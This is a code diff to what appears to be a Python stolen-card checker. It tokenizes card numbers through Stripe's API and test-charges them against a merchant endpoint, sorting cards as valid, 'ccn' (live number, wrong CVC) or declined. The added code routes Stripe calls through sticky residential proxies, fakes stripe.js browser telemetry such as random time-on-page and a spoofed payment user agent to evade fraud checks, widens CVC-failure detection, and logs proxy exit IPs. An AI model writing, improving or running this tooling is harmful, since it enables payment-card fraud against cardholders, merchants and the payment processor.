@@ -1,5 +1,6 @@
 import os
 import random
+import re
 import string
 import time
 import uuid
@@ -145,13 +146,17 @@ def _charge_retries() -> int:
 
 
 _CCN_ERROR_CODES = frozenset({"incorrect_cvc", "invalid_cvc"})
+_CCN_DECLINE_CODES = frozenset({"incorrect_cvc", "invalid_cvc"})
 
 _CCN_TEXT_FRAGMENTS = (
+    "security code is incorrect",
+    "security code is invalid",
     "security code",
     "incorrect_cvc",
     "invalid_cvc",
     "incorrect cvc",
-    "cvc_check",
+    '"cvc_check":"fail"',
+    '"cvc_check": "fail"',
     "verification code",
 )
 
@@ -161,11 +166,54 @@ def _charge_text_implies_ccn(text: str) -> bool:
     return any(fragment in lowered for fragment in _CCN_TEXT_FRAGMENTS)
 
 
+def _token_error_implies_ccn(err: Any) -> bool:
+    if not isinstance(err, dict):
+        return False
+    code = err.get("code")
+    if isinstance(code, str) and code in _CCN_ERROR_CODES:
+        return True
+    decline = err.get("decline_code")
+    if isinstance(decline, str) and decline in _CCN_DECLINE_CODES:
+        return True
+    message = err.get("message")
+    return isinstance(message, str) and _charge_text_implies_ccn(message)
+
+
+def _embedded_ccn_codes(text: str) -> set[str]:
+    if not text:
+        return set()
+    found: set[str] = set()
+    for match in re.finditer(
+        r'"(?:decline_code|code)"\s*:\s*"(incorrect_cvc|invalid_cvc)"',
+        text,
+        flags=re.IGNORECASE,
+    ):
+        found.add(match.group(1).lower())
+    return found
+
+
+def _stripe_session(session: str | None) -> str | None:
+    """Use sticky proxy session on Stripe calls when enabled (residential token IP)."""
+    if session and (http.stripe_proxy_all() or http.stripe_token_via_proxy()):
+        return session
+    return None
+
+
+def _charge_user_message(charge_json: Any, charge_res) -> str:
+    if isinstance(charge_json, dict):
+        for key in ("msg", "message"):
+            value = charge_json.get(key)
+            if isinstance(value, str) and value.strip():
+                return value
+    return charge_res.text[:500]
+
+
 def resolve_outcome(
     charge_text: str,
     *,
     cvc_check: str | None = None,
     token_error_code: str | None = None,
+    token_decline_code: str | None = None,
 ) -> str:
     lowered = charge_text.lower()
     if "true" in lowered or "payment successful" in lowered:
@@ -174,13 +222,41 @@ def resolve_outcome(
         return "valid"
     if token_error_code in _CCN_ERROR_CODES:
         return "ccn"
+    if token_decline_code in _CCN_DECLINE_CODES:
+        return "ccn"
     if cvc_check == "fail":
+        return "ccn"
+    if _embedded_ccn_codes(charge_text):
         return "ccn"
     if _charge_text_implies_ccn(charge_text):
         return "ccn"
     if "declined" in lowered:
         return "declined"
     return "declined"
+
+
+def _ccn_result(
+    *,
+    message: str,
+    brand: Any,
+    country: Any,
+    client_ip: str | None,
+    proxy_ip: str | None,
+    cvc_check: str | None,
+    amount: int,
+    started: float,
+) -> dict[str, Any]:
+    return {
+        "outcome": "ccn",
+        "message": message,
+        "brand": brand,
+        "country": country,
+        "cvc_check": cvc_check,
+        "client_ip": client_ip,
+        "proxy_ip": proxy_ip,
+        "amount": amount,
+        "elapsed": round(time.perf_counter() - started, 2),
+    }
 
 
 def _stripe_api_error(payload: dict, fallback: str) -> str:
@@ -212,6 +288,7 @@ async def check_card(
     if amount_env.isdigit():
         amount = int(amount_env)
 
+    proxy_session = _stripe_session(session)
     fingerprint = await http.post(
         "https://m.stripe.com/6",
         pdata={},
@@ -220,6 +297,7 @@ async def check_card(
             "accept": "application/json, text/plain, */*",
             "content-type": "application/x-www-form-urlencoded",
         },
+        session=proxy_session,
     )
     fp_body = fingerprint.json()
     if not isinstance(fp_body, dict):
@@ -239,6 +317,9 @@ async def check_card(
         "card[exp_month]": month,
         "card[exp_year]": year,
         "card[cvc]": cvc,
+        "time_on_page": str(random.randint(12_000, 90_000)),
+        "pasted_fields": "number",
+        "payment_user_agent": "stripe.js/bdb5ab0; stripe-js-v3/bdb5ab0; card-element",
     }
     token_res = await http.post(
         "https://api.stripe.com/v1/tokens",
@@ -250,28 +331,29 @@ async def check_card(
             "origin": "https://js.stripe.com",
             "referer": "https://js.stripe.com/",
         },
+        session=proxy_session,
     )
     token_body = token_res.json()
     if not isinstance(token_body, dict):
         raise ValueError(f"Stripe token: {token_res.text[:300]}")
     if "id" not in token_body:
         err = token_body.get("error")
-        code = err.get("code") if isinstance(err, dict) else None
         message = _stripe_api_error(token_body, token_res.text[:300])
-        if code in _CCN_ERROR_CODES:
+        if _token_error_implies_ccn(err):
             card = err.get("card") if isinstance(err, dict) else None
             if not isinstance(card, dict):
                 card = {}
-            return {
-                "outcome": "ccn",
-                "message": message,
-                "brand": card.get("brand"),
-                "country": card.get("country"),
-                "client_ip": None,
-                "proxy_ip": None,
-                "amount": amount,
-                "elapsed": round(time.perf_counter() - started, 2),
-            }
+            proxy_ip = await _proxy_exit_ip(session) if http.proxy_enabled() else None
+            return _ccn_result(
+                message=message,
+                brand=card.get("brand"),
+                country=card.get("country"),
+                client_ip=None,
+                proxy_ip=proxy_ip,
+                cvc_check=None,
+                amount=amount,
+                started=started,
+            )
         raise ValueError(f"Stripe token: {message}")
 
     token_id = token_body["id"]
@@ -284,6 +366,19 @@ async def check_card(
     cvc_check = card.get("cvc_check")
     if not isinstance(cvc_check, str):
         cvc_check = None
+
+    if cvc_check == "fail":
+        proxy_ip = await _proxy_exit_ip(session) if http.proxy_enabled() else None
+        return _ccn_result(
+            message="Stripe security code check failed at tokenization (cvc_check: fail).",
+            brand=card.get("brand"),
+            country=card.get("country"),
+            client_ip=client_ip,
+            proxy_ip=proxy_ip,
+            cvc_check=cvc_check,
+            amount=amount,
+            started=started,
+        )
 
     charge_payload = _build_charge_payload(charge_url, identity, token_id, amount)
     charge_headers = _charge_headers(charge_url)
@@ -320,13 +415,11 @@ async def check_card(
     charge_json = None
     try:
         charge_json = charge_res.json()
-        if isinstance(charge_json, dict):
-            message = charge_json.get("msg", charge_res.text)
-        elif charge_json is not None:
+        message = _charge_user_message(charge_json, charge_res)
+        if charge_json is not None and not isinstance(charge_json, dict):
             message = f"{charge_json}"
-        else:
-            message = charge_res.text[:500]
     except ValueError:
+        charge_json = None
         message = charge_res.text[:500]
 
     if charge_res.status_code >= 400:
